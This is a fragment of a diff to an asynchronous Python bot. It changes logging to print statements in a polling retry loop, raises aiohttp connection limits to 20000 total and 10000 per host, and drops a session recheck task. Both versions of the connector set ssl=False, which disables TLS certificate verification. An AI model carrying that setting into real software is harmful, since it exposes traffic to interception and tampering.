         except (aiohttp.ClientError, asyncio.TimeoutError) as e:
-            log.warning(f"Polling error: {e}. Reconnecting in {backoff}s…")
+            print(f"Polling connection error: {e}. Reconnecting in {backoff}s...")
             await asyncio.sleep(backoff)
             backoff = min(backoff * 2, 60)
         except Exception as e:
-            log.error(f"Unexpected polling error: {e}. Reconnecting in {backoff}s…")
+            print(f"Unexpected polling error: {e}. Reconnecting in {backoff}s...")
             await asyncio.sleep(backoff)
             backoff = min(backoff * 2, 60)
 
-# ── Entry point ───────────────────────────────────────────────────────────
+# ───────────────────────────────────────────────────────────
+# Main
+# ───────────────────────────────────────────────────────────
 async def main():
     global session, _connector
-    _connector = aiohttp.TCPConnector(limit=1000, ttl_dns_cache=300, ssl=False)
-    session    = aiohttp.ClientSession(
+    _connector = aiohttp.TCPConnector(
+        limit=20000, limit_per_host=10000,
+        ttl_dns_cache=300, ssl=False
+    )
+    session = aiohttp.ClientSession(
         timeout=aiohttp.ClientTimeout(total=30),
-        connector=_connector,
-        connector_owner=False
+        connector=_connector, connector_owner=False
     )
     try:
         asyncio.create_task(web_server())
         asyncio.create_task(github_update_scheduler())
-        asyncio.create_task(session_recheck_scheduler())
-        log.info("🚀 Bot started successfully! Updated: 2026-10-19")
         await start_polling()
     finally:
         await session.close()
